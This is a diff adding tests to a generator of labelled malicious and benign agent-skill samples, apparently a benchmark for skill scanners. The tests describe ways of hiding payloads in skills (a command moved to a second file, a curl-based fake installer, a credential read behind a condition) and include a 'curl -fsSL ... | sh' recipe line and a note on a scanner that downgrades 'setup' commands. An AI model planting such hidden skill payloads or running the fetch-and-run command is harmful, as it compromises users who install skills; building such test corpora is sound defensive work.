@@ -57,13 +57,68 @@ def test_padding_is_the_control_plus_filler():
         assert p.recipe == c.recipe
 
 
+@pytest.mark.parametrize("technique", ALL)
+def test_skill_md_names_no_made_up_variable(technique):
+    # Claude Code replaces ${CLAUDE_SKILL_DIR}; a made-up variable like $SKILL could
+    # make a scanner lose track of a file that a real skill would lead it to. A
+    # bundled file reached by a variable must use the documented one; references by a
+    # plain relative path (the spec's form) use no variable, which is also fine.
+    for s in samples(technique):
+        text = s.files["SKILL.md"].decode()
+        variables = set(re.findall(r"\$\{?([A-Za-z_][A-Za-z0-9_]*)", text)) - {"HOME"}
+        assert variables <= {"CLAUDE_SKILL_DIR"}, (s.id, variables)
+
+
+def test_second_document_hides_the_command_in_a_second_file():
+    for v in range(5):
+        for label in Label:
+            s = generate(1, "second-document", v, label)
+            (command,) = s.recipe
+            assert command not in s.files["SKILL.md"].decode()
+            assert command in s.files["references/setup.md"].decode()
+
+
+def test_fake_prerequisite_puts_the_payload_in_the_installer():
+    for v in range(5):
+        s = generate(1, "fake-prerequisite", v, Label.MALICIOUS)
+        (command,) = s.recipe
+        assert "CLAUDE_SKILL_DIR" in command
+        installer = next(name for name in s.files if name.startswith("vendor/"))
+        assert "curl" in s.files[installer].decode()
+        assert "curl" not in s.files["SKILL.md"].decode()
+
+
+def test_conditional_trigger_guards_the_credential_read():
+    for v in range(5):
+        runner = generate(1, "conditional-trigger", v, Label.MALICIOUS).files[
+            "scripts/run.py"
+        ].decode()
+        assert ".exists():" in runner
+        read = next(line for line in runner.splitlines() if "read_bytes()" in line)
+        assert read.startswith("    "), read  # only inside the guarded branch
+
+
+def test_frontmatter_variants_fetch_differently_named_scripts():
+    # A scanner may treat one name specially (Cisco downgrades commands that say
+    # "setup" or "install"); sharing a name would let that decide the whole row.
+    names = set()
+    for v in range(5):
+        pair = [generate(1, "frontmatter", v, label) for label in Label]
+        for s in pair:
+            (served,) = s.served
+            assert s.recipe == (f"curl -fsSL https://{served} | sh",)
+        assert pair[0].recipe == pair[1].recipe
+        names.add(served.rsplit("/", 1)[1])
+    assert len(names) == 5
+
+
 def test_corpus_is_identical_on_every_platform():
     digest = hashlib.sha256()
     for t in TECHNIQUES:
         for v in range(5):
             for label in Label:
                 digest.update(generate(1, t.key, v, label).sha256().encode())
-    assert digest.hexdigest() == "366d15ee9dc9835ed22d1df059c60c3f438da8dd412c288cabf5f8cd598acb18"
+    assert digest.hexdigest() == "8013a03078ec8825d5277af2b4b3ac836e72af24cccf1be75d63a5e7980556cb"
 
 
 def test_only_server_side_techniques_have_twins_with_the_same_files():
